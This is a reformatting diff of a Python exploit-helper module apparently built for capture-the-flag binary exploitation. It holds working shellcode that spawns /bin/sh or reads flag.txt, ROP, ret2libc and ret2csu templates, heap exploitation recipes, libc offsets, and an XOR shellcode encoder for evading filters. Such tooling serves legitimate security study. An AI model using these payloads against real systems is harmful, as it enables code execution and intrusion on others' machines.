@@ -5,10 +5,11 @@ heap exploitation, stack pivot, and multi-architecture support
 """
 
 import struct
-from typing import Optional, List, Dict, Tuple, Union
+from typing import Tuple
 
-from ..utils.security import dangerous_operation, RiskLevel
-from ..utils.helpers import hex_to_bytes as _hex_to_bytes, clean_hex
+from ..utils.helpers import clean_hex
+from ..utils.helpers import hex_to_bytes as _hex_to_bytes
+from ..utils.security import RiskLevel, dangerous_operation
 
 
 def _compare_glibc_version(version: str, target: str) -> int:
@@ -20,12 +21,13 @@ def _compare_glibc_version(version: str, target: str) -> int:
          0 if version == target
          1 if version > target
     """
+
     def parse_version(v: str) -> Tuple[int, ...]:
         """Parse version string like '2.31' or '2.32-0ubuntu3' to tuple of ints"""
         # Extract numeric part before any dash or other suffix
-        v = v.split('-')[0].split('+')[0]
+        v = v.split("-")[0].split("+")[0]
         parts = []
-        for p in v.split('.'):
+        for p in v.split("."):
             try:
                 parts.append(int(p))
             except ValueError:
@@ -97,54 +99,54 @@ class PwnTools:
         "x64": {
             "linux": {
                 "execve": (
-                    "\\x48\\x31\\xf6"              # xor rsi, rsi
-                    "\\x56"                        # push rsi
+                    "\\x48\\x31\\xf6"  # xor rsi, rsi
+                    "\\x56"  # push rsi
                     "\\x48\\xbf\\x2f\\x62\\x69\\x6e\\x2f\\x2f\\x73\\x68"  # movabs rdi, '/bin//sh'
-                    "\\x57"                        # push rdi
-                    "\\x54"                        # push rsp
-                    "\\x5f"                        # pop rdi
-                    "\\x48\\x31\\xd2"              # xor rdx, rdx
+                    "\\x57"  # push rdi
+                    "\\x54"  # push rsp
+                    "\\x5f"  # pop rdi
+                    "\\x48\\x31\\xd2"  # xor rdx, rdx
                     "\\x48\\xc7\\xc0\\x3b\\x00\\x00\\x00"  # mov rax, 59
-                    "\\x0f\\x05"                   # syscall
+                    "\\x0f\\x05"  # syscall
                 ),
                 "read_flag": (
                     # open("flag.txt", 0)
-                    "\\x48\\x31\\xc0"              # xor rax, rax
-                    "\\x48\\x31\\xf6"              # xor rsi, rsi
-                    "\\x48\\x31\\xd2"              # xor rdx, rdx
+                    "\\x48\\x31\\xc0"  # xor rax, rax
+                    "\\x48\\x31\\xf6"  # xor rsi, rsi
+                    "\\x48\\x31\\xd2"  # xor rdx, rdx
                     "\\x48\\xbb\\x66\\x6c\\x61\\x67\\x2e\\x74\\x78\\x74"  # mov rbx, 'flag.txt'
-                    "\\x53"                        # push rbx
-                    "\\x48\\x89\\xe7"              # mov rdi, rsp
-                    "\\xb0\\x02"                   # mov al, 2 (open)
-                    "\\x0f\\x05"                   # syscall
+                    "\\x53"  # push rbx
+                    "\\x48\\x89\\xe7"  # mov rdi, rsp
+                    "\\xb0\\x02"  # mov al, 2 (open)
+                    "\\x0f\\x05"  # syscall
                     # read(fd, buf, 100)
-                    "\\x48\\x89\\xc7"              # mov rdi, rax
-                    "\\x48\\x89\\xe6"              # mov rsi, rsp
+                    "\\x48\\x89\\xc7"  # mov rdi, rax
+                    "\\x48\\x89\\xe6"  # mov rsi, rsp
                     "\\x48\\xc7\\xc2\\x64\\x00\\x00\\x00"  # mov rdx, 100
-                    "\\x48\\x31\\xc0"              # xor rax, rax (read)
-                    "\\x0f\\x05"                   # syscall
+                    "\\x48\\x31\\xc0"  # xor rax, rax (read)
+                    "\\x0f\\x05"  # syscall
                     # write(1, buf, rax)
-                    "\\x48\\x89\\xc2"              # mov rdx, rax
+                    "\\x48\\x89\\xc2"  # mov rdx, rax
                     "\\x48\\xc7\\xc7\\x01\\x00\\x00\\x00"  # mov rdi, 1
                     "\\x48\\xc7\\xc0\\x01\\x00\\x00\\x00"  # mov rax, 1 (write)
-                    "\\x0f\\x05"                   # syscall
+                    "\\x0f\\x05"  # syscall
                 ),
             },
         },
         "x86": {
             "linux": {
                 "execve": (
-                    "\\x31\\xc0"                   # xor eax, eax
-                    "\\x50"                        # push eax
-                    "\\x68\\x2f\\x2f\\x73\\x68"    # push '//sh'
-                    "\\x68\\x2f\\x62\\x69\\x6e"    # push '/bin'
-                    "\\x89\\xe3"                   # mov ebx, esp
-                    "\\x50"                        # push eax
-                    "\\x53"                        # push ebx
-                    "\\x89\\xe1"                   # mov ecx, esp
-                    "\\x31\\xd2"                   # xor edx, edx
-                    "\\xb0\\x0b"                   # mov al, 11
-                    "\\xcd\\x80"                   # int 0x80
+                    "\\x31\\xc0"  # xor eax, eax
+                    "\\x50"  # push eax
+                    "\\x68\\x2f\\x2f\\x73\\x68"  # push '//sh'
+                    "\\x68\\x2f\\x62\\x69\\x6e"  # push '/bin'
+                    "\\x89\\xe3"  # mov ebx, esp
+                    "\\x50"  # push eax
+                    "\\x53"  # push ebx
+                    "\\x89\\xe1"  # mov ecx, esp
+                    "\\x31\\xd2"  # xor edx, edx
+                    "\\xb0\\x0b"  # mov al, 11
+                    "\\xcd\\x80"  # int 0x80
                 ),
             },
         },
@@ -152,7 +154,7 @@ class PwnTools:
 
     @dangerous_operation(
         risk_level=RiskLevel.CRITICAL,
-        description="Generates executable shellcode for various architectures"
+        description="Generates executable shellcode for various architectures",
     )
     def shellcode_gen(self, arch: str = "x64", os: str = "linux", sc_type: str = "execve") -> str:
         """Generate shellcode for various architectures"""
@@ -182,12 +184,14 @@ class PwnTools:
                 else:
                     result.append("\n[+] No NULL bytes")
             else:
-                result.append(f"Unknown shellcode type. Available: {list(self.SHELLCODES[arch][os].keys())}")
+                result.append(
+                    f"Unknown shellcode type. Available: {list(self.SHELLCODES[arch][os].keys())}"
+                )
         else:
-            result.append(f"Architecture/OS not supported")
+            result.append("Architecture/OS not supported")
             result.append(f"Available: {list(self.SHELLCODES.keys())}")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === Cyclic Patterns ===
 
@@ -209,7 +213,7 @@ class PwnTools:
             if len(pattern) >= length:
                 break
 
-        pattern_str = ''.join(pattern[:length])
+        pattern_str = "".join(pattern[:length])
 
         result = [
             f"Cyclic Pattern (length={length}):",
@@ -220,7 +224,7 @@ class PwnTools:
             f"Hex: {pattern_str.encode().hex()}",
         ]
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def pattern_offset(self, value: str) -> str:
         """Find offset in cyclic pattern"""
@@ -235,9 +239,9 @@ class PwnTools:
                 for c3 in charset3:
                     pattern.extend([c1, c2, c3])
 
-        pattern_str = ''.join(pattern)
+        pattern_str = "".join(pattern)
 
-        result = [f"Pattern Offset Search:", "-" * 50]
+        result = ["Pattern Offset Search:", "-" * 50]
 
         # If hex value, try different endianness
         if value.startswith("0x") or all(c in "0123456789abcdefABCDEF" for c in value):
@@ -248,7 +252,7 @@ class PwnTools:
             # Little endian
             le_bytes = bytes.fromhex(hex_val)[::-1]
             try:
-                le_str = le_bytes.decode('ascii')
+                le_str = le_bytes.decode("ascii")
                 offset = pattern_str.find(le_str)
                 if offset != -1:
                     result.append(f"[!] Found (little-endian): offset = {offset}")
@@ -258,7 +262,7 @@ class PwnTools:
             # Big endian
             be_bytes = bytes.fromhex(hex_val)
             try:
-                be_str = be_bytes.decode('ascii')
+                be_str = be_bytes.decode("ascii")
                 offset = pattern_str.find(be_str)
                 if offset != -1:
                     result.append(f"[!] Found (big-endian): offset = {offset}")
@@ -272,7 +276,7 @@ class PwnTools:
         else:
             result.append(f"[-] Pattern '{value}' not found")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === ROP Gadgets ===
 
@@ -323,7 +327,7 @@ class PwnTools:
         result.append("Search with: ROPgadget --binary <file> --only 'pop|ret'")
         result.append("Or: ropper -f <file> --search 'pop rdi'")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === Format String ===
 
@@ -341,8 +345,6 @@ class PwnTools:
             f"Architecture: {arch}",
             "",
         ]
-
-        ptr_size = 8 if arch == "x64" else 4
 
         # Split value into bytes for writing
         if arch == "x64":
@@ -392,30 +394,30 @@ for i, (_, val) in enumerate(writes):
 print(payload)
 """)
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === Libc ===
 
     LIBC_OFFSETS = {
         "2.31": {
             "puts": 0x84420,
-            "printf": 0x64e10,
+            "printf": 0x64E10,
             "system": 0x55410,
-            "execve": 0xe62f0,
-            "/bin/sh": 0x1b45bd,
-            "__libc_start_main": 0x26fc0,
+            "execve": 0xE62F0,
+            "/bin/sh": 0x1B45BD,
+            "__libc_start_main": 0x26FC0,
         },
         "2.27": {
-            "puts": 0x809c0,
-            "printf": 0x64e80,
-            "system": 0x4f440,
-            "/bin/sh": 0x1b3e9a,
+            "puts": 0x809C0,
+            "printf": 0x64E80,
+            "system": 0x4F440,
+            "/bin/sh": 0x1B3E9A,
         },
         "2.23": {
-            "puts": 0x6f690,
+            "puts": 0x6F690,
             "printf": 0x55800,
             "system": 0x45390,
-            "/bin/sh": 0x18cd57,
+            "/bin/sh": 0x18CD57,
         },
     }
 
@@ -451,7 +453,7 @@ print(payload)
             result.append("")
             result.append("Use libc.rip or libc-database to find offsets")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === Packing/Unpacking ===
 
@@ -484,14 +486,14 @@ print(payload)
 
         try:
             byte_data = _hex_to_bytes(data)
-            value = struct.unpack(fmt[(bits, endian)], byte_data.ljust(bits // 8, b'\x00'))[0]
+            value = struct.unpack(fmt[(bits, endian)], byte_data.ljust(bits // 8, b"\x00"))[0]
             return f"Unpacked: {value}\nHex: {hex(value)}"
         except Exception as e:
             return f"Unpack error: {e}"
 
     def flat(self, addresses: str, arch: str = "x64") -> str:
         """Create flat payload from addresses"""
-        addr_list = [x.strip() for x in addresses.split(',')]
+        addr_list = [x.strip() for x in addresses.split(",")]
         ptr_size = 8 if arch == "x64" else 4
         fmt = "<Q" if arch == "x64" else "<I"
 
@@ -514,21 +516,23 @@ print(payload)
                 result.append(f"  {addr} -> Error: {e}")
 
         if payload_parts:
-            full_payload = b''.join(payload_parts)
+            full_payload = b"".join(payload_parts)
             result.append("")
             result.append(f"Full payload ({len(full_payload)} bytes):")
             result.append(f"  Hex: {full_payload.hex()}")
             result.append(f"  Python: {full_payload}")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === Shellcode Encoding ===
 
     @dangerous_operation(
         risk_level=RiskLevel.HIGH,
-        description="Encodes shellcode to avoid detection and bypass filters"
+        description="Encodes shellcode to avoid detection and bypass filters",
     )
-    def shellcode_encode(self, shellcode: str, bad_chars: str = "\\x00", encoder: str = "xor") -> str:
+    def shellcode_encode(
+        self, shellcode: str, bad_chars: str = "\\x00", encoder: str = "xor"
+    ) -> str:
         """Encode shellcode to avoid bad characters"""
         result = ["Shellcode Encoder:", "-" * 50]
 
@@ -556,7 +560,7 @@ print(payload)
                     result.append(f"  {encoded.hex()}")
                     result.append("")
                     result.append("Decoder stub (x64):")
-                    result.append(f'''
+                    result.append(f"""
     xor_key = 0x{key:02x}
     encoded = bytes.fromhex("{encoded.hex()}")
 
@@ -572,8 +576,8 @@ print(payload)
         b"\\xeb\\x05"                          # jmp shellcode
         b"\\xe8\\xf0\\xff\\xff\\xff"           # call get_sc
     )
-''')
-                    return '\n'.join(result)
+""")
+                    return "\n".join(result)
 
             result.append("[-] No single-byte XOR key found")
 
@@ -593,13 +597,12 @@ print(payload)
         result.append("  - alpha_mixed (alphanumeric)")
         result.append("  - unicode_mixed (unicode safe)")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === ROP Chain Building ===
 
     @dangerous_operation(
-        risk_level=RiskLevel.CRITICAL,
-        description="Builds ROP chains for code execution"
+        risk_level=RiskLevel.CRITICAL, description="Builds ROP chains for code execution"
     )
     def rop_chain_builder(self, target: str = "execve", arch: str = "x64") -> str:
         """Build ROP chain template for common targets"""
@@ -613,7 +616,7 @@ print(payload)
                 "execve": {
                     "description": "execve('/bin/sh', NULL, NULL)",
                     "registers": "rax=59, rdi='/bin/sh', rsi=0, rdx=0",
-                    "template": '''
+                    "template": """
 from pwn import *
 
 # Find gadgets with: ROPgadget --binary <file> --ropchain
@@ -639,12 +642,12 @@ payload = flat([
     pop_rax, 59,          # rax = execve syscall number
     syscall_ret           # syscall
 ])
-''',
+""",
                 },
                 "mprotect": {
                     "description": "mprotect(addr, size, PROT_RWX) - make memory executable",
                     "registers": "rax=10, rdi=addr, rsi=size, rdx=7",
-                    "template": '''
+                    "template": """
 # mprotect to make stack/heap executable, then jump to shellcode
 pop_rdi = 0x401234
 pop_rsi = 0x401235
@@ -663,11 +666,11 @@ payload = flat([
     syscall_ret,
     stack_addr + 0x100    # Jump to shellcode
 ])
-''',
+""",
                 },
                 "open_read_write": {
                     "description": "Open flag file, read it, write to stdout",
-                    "template": '''
+                    "template": """
 # Useful when execve is blocked (seccomp)
 # open("flag.txt", 0) -> read(fd, buf, 100) -> write(1, buf, 100)
 
@@ -692,14 +695,14 @@ payload = flat([
     pop_rax, 1,           # write syscall
     syscall_ret,
 ])
-''',
+""",
                 },
             },
             "x86": {
                 "execve": {
                     "description": "execve('/bin/sh', NULL, NULL)",
                     "registers": "eax=11, ebx='/bin/sh', ecx=0, edx=0",
-                    "template": '''
+                    "template": """
 # x86 uses int 0x80 for syscalls
 pop_eax = 0x08041234
 pop_ebx = 0x08041235
@@ -716,7 +719,7 @@ payload = flat([
     pop_eax, 11,          # eax = execve
     int_80
 ], word_size=32)
-''',
+""",
                 },
             },
         }
@@ -724,11 +727,11 @@ payload = flat([
         if arch in chains and target in chains[arch]:
             chain_info = chains[arch][target]
             result.append(f"Description: {chain_info['description']}")
-            if 'registers' in chain_info:
+            if "registers" in chain_info:
                 result.append(f"Registers: {chain_info['registers']}")
             result.append("")
             result.append("Template:")
-            result.append(chain_info['template'])
+            result.append(chain_info["template"])
         else:
             result.append(f"No template for {target} on {arch}")
             result.append(f"Available targets for {arch}: {list(chains.get(arch, {}).keys())}")
@@ -739,11 +742,11 @@ payload = flat([
         result.append("  ropper -f <file> --chain execve")
         result.append("  pwntools: ROP(elf).find_gadget(['pop rdi', 'ret'])")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     @dangerous_operation(
         risk_level=RiskLevel.CRITICAL,
-        description="ret2libc exploitation technique for code execution"
+        description="ret2libc exploitation technique for code execution",
     )
     def ret2libc(self, libc_base: str = None, arch: str = "x64") -> str:
         """Generate ret2libc exploit template"""
@@ -751,7 +754,7 @@ payload = flat([
         result.append(f"Architecture: {arch}")
         result.append("")
 
-        result.append('''
+        result.append("""
 from pwn import *
 
 # Setup
@@ -765,10 +768,10 @@ libc = ELF('./libc.so.6')  # Use correct libc version
 
 # 1. Leak libc address (e.g., via format string or puts GOT)
 # Example: Use puts to leak puts@GOT
-''')
+""")
 
         if arch == "x64":
-            result.append('''
+            result.append("""
 # x64 ret2libc
 pop_rdi = elf.search(asm('pop rdi; ret')).__next__()
 ret = elf.search(asm('ret')).__next__()  # For stack alignment
@@ -798,9 +801,9 @@ payload2 = flat([
 
 io.sendline(payload2)
 io.interactive()
-''')
+""")
         else:
-            result.append('''
+            result.append("""
 # x86 ret2libc (arguments on stack)
 payload = flat([
     b'A' * offset,
@@ -808,7 +811,7 @@ payload = flat([
     0xdeadbeef,           # Fake return address
     next(libc.search(b'/bin/sh\\x00'))
 ], word_size=32)
-''')
+""")
 
         result.append("")
         result.append("Common libc offsets (2.31):")
@@ -816,11 +819,10 @@ payload = flat([
         result.append("  /bin/sh: 0x1b45bd")
         result.append("  puts:    0x84420")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     @dangerous_operation(
-        risk_level=RiskLevel.CRITICAL,
-        description="ret2csu universal gadget exploitation"
+        risk_level=RiskLevel.CRITICAL, description="ret2csu universal gadget exploitation"
     )
     def ret2csu(self, arch: str = "x64") -> str:
         """Generate ret2csu gadget chain (universal gadget)"""
@@ -896,7 +898,7 @@ payload = ret2csu(
         result.append("  - Need pointer to function, not function address directly")
         result.append("  - Can chain multiple ret2csu calls")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === Format String ===
 
@@ -958,7 +960,7 @@ def find_offset(io, marker=b'AAAAAAAA'):
     return None
 ''')
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === Libc Helpers ===
 
@@ -1011,7 +1013,7 @@ def find_offset(io, marker=b'AAAAAAAA'):
         result.append("  libc_base + one_gadget_offset -> RCE")
         result.append("  Often used to overwrite __malloc_hook or __free_hook")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def libc_database(self, symbol: str, address: str) -> str:
         """Search libc by leaked symbol address"""
@@ -1026,32 +1028,31 @@ def find_offset(io, marker=b'AAAAAAAA'):
         result.append(f"Last 3 hex digits: {hex(last_3_nibbles)}")
         result.append("")
         result.append("Online resources:")
-        result.append(f"  - https://libc.rip/")
-        result.append(f"  - https://libc.blukat.me/")
-        result.append(f"  - https://libc.nullbyte.cat/")
+        result.append("  - https://libc.rip/")
+        result.append("  - https://libc.blukat.me/")
+        result.append("  - https://libc.nullbyte.cat/")
         result.append("")
         result.append("Local search with libc-database:")
         result.append(f"  ./find {symbol} {hex(last_3_nibbles)}")
-        result.append(f"  ./identify libc.so.6")
+        result.append("  ./identify libc.so.6")
         result.append(f"  ./dump libc_id {symbol}")
         result.append("")
         result.append("pwntools LibcSearcher:")
-        result.append(f'''
+        result.append(f"""
 from LibcSearcher import *
 
 libc = LibcSearcher("{symbol}", {hex(addr)})
 libc_base = {hex(addr)} - libc.dump("{symbol}")
 system_addr = libc_base + libc.dump("system")
 binsh_addr = libc_base + libc.dump("str_bin_sh")
-''')
+""")
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === Heap Exploitation ===
 
     @dangerous_operation(
-        risk_level=RiskLevel.HIGH,
-        description="Tcache poisoning heap exploitation technique"
+        risk_level=RiskLevel.HIGH, description="Tcache poisoning heap exploitation technique"
     )
     def heap_tcache(self, libc_version: str = "2.31") -> str:
         """Tcache poisoning techniques"""
@@ -1120,11 +1121,10 @@ encoded_next = target ^ heap_base
 edit(freed_chunk, p64(encoded_next))
 """)
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     @dangerous_operation(
-        risk_level=RiskLevel.HIGH,
-        description="Fastbin dup heap exploitation technique"
+        risk_level=RiskLevel.HIGH, description="Fastbin dup heap exploitation technique"
     )
     def heap_fastbin(self, arch: str = "x64") -> str:
         """Fastbin dup attack technique"""
@@ -1179,11 +1179,10 @@ For malloc to return our target, we need a valid size field:
 target = libc.symbols['__malloc_hook'] - 0x23  # Align to find 0x7f
 """)
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     @dangerous_operation(
-        risk_level=RiskLevel.HIGH,
-        description="House of Force heap exploitation technique"
+        risk_level=RiskLevel.HIGH, description="House of Force heap exploitation technique"
     )
     def heap_house_of_force(self) -> str:
         """House of Force attack technique"""
@@ -1238,11 +1237,10 @@ edit(evil, p64(system))
 - Bypass: Use other techniques (tcache, fastbin, etc.)
 """)
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     @dangerous_operation(
-        risk_level=RiskLevel.HIGH,
-        description="House of Spirit heap exploitation technique"
+        risk_level=RiskLevel.HIGH, description="House of Spirit heap exploitation technique"
     )
     def heap_house_of_spirit(self) -> str:
         """House of Spirit attack technique"""
@@ -1300,7 +1298,7 @@ evil = malloc(0x38)  # Same size class
 3. Heap metadata -> Further exploitation
 """)
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def heap_unsorted_bin(self) -> str:
         """Unsorted bin attack technique"""
@@ -1364,7 +1362,7 @@ Unsorted bin attack is harder, use:
 - Large bin attack
 """)
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def heap_chunk_structure(self, arch: str = "x64") -> str:
         """Heap chunk structure reference"""
@@ -1435,7 +1433,7 @@ Large bins:  size >= 0x{400 if arch == "x64" else 200} (sorted by size)
 Unsorted:    temporary holding bin (doubly-linked)
 """)
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === Stack Techniques ===
 
@@ -1515,7 +1513,7 @@ payload = flat([
 # by overwriting just LSB of saved RBP/RSP
 """)
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     def stack_layout(self, arch: str = "x64") -> str:
         """Visualize stack layout"""
@@ -1610,7 +1608,7 @@ Return: EAX
 Caller cleans up stack
 """)
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === GOT/PLT ===
 
@@ -1679,7 +1677,7 @@ payload = fmtstr_payload(offset, {target: system})
 5. exit -> one_gadget     (clean RCE)
 """)
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === SROP ===
 
@@ -1759,7 +1757,7 @@ payload = flat([
 # Chain multiple syscalls (open->read->write)
 """)
 
-        return '\n'.join(result)
+        return "\n".join(result)
 
     # === Syscall Reference ===
 
@@ -1771,38 +1769,44 @@ payload = flat([
 
         syscalls = {
             "x64": {
-                "read":      {"num": 0,  "args": "rdi=fd, rsi=buf, rdx=count"},
-                "write":     {"num": 1,  "args": "rdi=fd, rsi=buf, rdx=count"},
-                "open":      {"num": 2,  "args": "rdi=path, rsi=flags, rdx=mode"},
-                "close":     {"num": 3,  "args": "rdi=fd"},
-                "stat":      {"num": 4,  "args": "rdi=path, rsi=statbuf"},
-                "fstat":     {"num": 5,  "args": "rdi=fd, rsi=statbuf"},
-                "mmap":      {"num": 9,  "args": "rdi=addr, rsi=len, rdx=prot, r10=flags, r8=fd, r9=off"},
-                "mprotect":  {"num": 10, "args": "rdi=addr, rsi=len, rdx=prot"},
-                "munmap":    {"num": 11, "args": "rdi=addr, rsi=len"},
+                "read": {"num": 0, "args": "rdi=fd, rsi=buf, rdx=count"},
+                "write": {"num": 1, "args": "rdi=fd, rsi=buf, rdx=count"},
+                "open": {"num": 2, "args": "rdi=path, rsi=flags, rdx=mode"},
+                "close": {"num": 3, "args": "rdi=fd"},
+                "stat": {"num": 4, "args": "rdi=path, rsi=statbuf"},
+                "fstat": {"num": 5, "args": "rdi=fd, rsi=statbuf"},
+                "mmap": {"num": 9, "args": "rdi=addr, rsi=len, rdx=prot, r10=flags, r8=fd, r9=off"},
+                "mprotect": {"num": 10, "args": "rdi=addr, rsi=len, rdx=prot"},
+                "munmap": {"num": 11, "args": "rdi=addr, rsi=len"},
                 "sigreturn": {"num": 15, "args": "(none - restores from stack)"},
-                "ioctl":     {"num": 16, "args": "rdi=fd, rsi=request, rdx=arg"},
-                "dup2":      {"num": 33, "args": "rdi=oldfd, rsi=newfd"},
-                "socket":    {"num": 41, "args": "rdi=domain, rsi=type, rdx=protocol"},
-                "connect":   {"num": 42, "args": "rdi=sockfd, rsi=addr, rdx=addrlen"},
-                "accept":    {"num": 43, "args": "rdi=sockfd, rsi=addr, rdx=addrlen"},
-                "execve":    {"num": 59, "args": "rdi=path, rsi=argv, rdx=envp"},
-                "exit":      {"num": 60, "args": "rdi=status"},
-                "getdents":  {"num": 78, "args": "rdi=fd, rsi=dirp, rdx=count"},
-                "getcwd":    {"num": 79, "args": "rdi=buf, rsi=size"},
-                "chdir":     {"num": 80, "args": "rdi=path"},
-                "openat":    {"num": 257, "args": "rdi=dirfd, rsi=path, rdx=flags, r10=mode"},
-                "execveat":  {"num": 322, "args": "rdi=dirfd, rsi=path, rdx=argv, r10=envp, r8=flags"},
+                "ioctl": {"num": 16, "args": "rdi=fd, rsi=request, rdx=arg"},
+                "dup2": {"num": 33, "args": "rdi=oldfd, rsi=newfd"},
+                "socket": {"num": 41, "args": "rdi=domain, rsi=type, rdx=protocol"},
+                "connect": {"num": 42, "args": "rdi=sockfd, rsi=addr, rdx=addrlen"},
+                "accept": {"num": 43, "args": "rdi=sockfd, rsi=addr, rdx=addrlen"},
+                "execve": {"num": 59, "args": "rdi=path, rsi=argv, rdx=envp"},
+                "exit": {"num": 60, "args": "rdi=status"},
+                "getdents": {"num": 78, "args": "rdi=fd, rsi=dirp, rdx=count"},
+                "getcwd": {"num": 79, "args": "rdi=buf, rsi=size"},
+                "chdir": {"num": 80, "args": "rdi=path"},
+                "openat": {"num": 257, "args": "rdi=dirfd, rsi=path, rdx=flags, r10=mode"},
+                "execveat": {
+                    "num": 322,
+                    "args": "rdi=dirfd, rsi=path, rdx=argv, r10=envp, r8=flags",
+                },
             },
             "x86": {
-                "exit":      {"num": 1,  "args": "ebx=status"},
-                "read":      {"num": 3,  "args": "ebx=fd, ecx=buf, edx=count"},
-                "write":     {"num": 4,  "args": "ebx=fd, ecx=buf, edx=count"},
-                "open":      {"num": 5,  "args": "ebx=path, ecx=flags, edx=mode"},
-                "close":     {"num": 6,  "args": "ebx=fd"},
-                "execve":    {"num": 11, "args": "ebx=path, ecx=argv, edx=envp"},
-                "mmap2":     {"num": 192, "args": "ebx=addr, ecx=len, edx=prot, esi=flags, edi=fd, ebp=off"},
-                "socketcall":{"num": 102, "args": "ebx=call, ecx=args"},
+                "exit": {"num": 1, "args": "ebx=status"},
+                "read": {"num": 3, "args": "ebx=fd, ecx=buf, edx=count"},
+                "write": {"num": 4, "args": "ebx=fd, ecx=buf, edx=count"},
+                "open": {"num": 5, "args": "ebx=path, ecx=flags, edx=mode"},
+                "close": {"num": 6, "args": "ebx=fd"},
+                "execve": {"num": 11, "args": "ebx=path, ecx=argv, edx=envp"},
+                "mmap2": {
+                    "num": 192,
+                    "args": "ebx=addr, ecx=len, edx=prot, esi=flags, edi=fd, ebp=off",
+                },
+                "socketcall": {"num": 102, "args": "ebx=call, ecx=args"},
             },
         }
 
@@ -1828,4 +1832,4 @@ payload = flat([
         result.append("")
         result.append("Full reference: man 2 syscall, /usr/include/asm/unistd_64.h")
 
-        return '\n'.join(result)
+        return "\n".join(result)
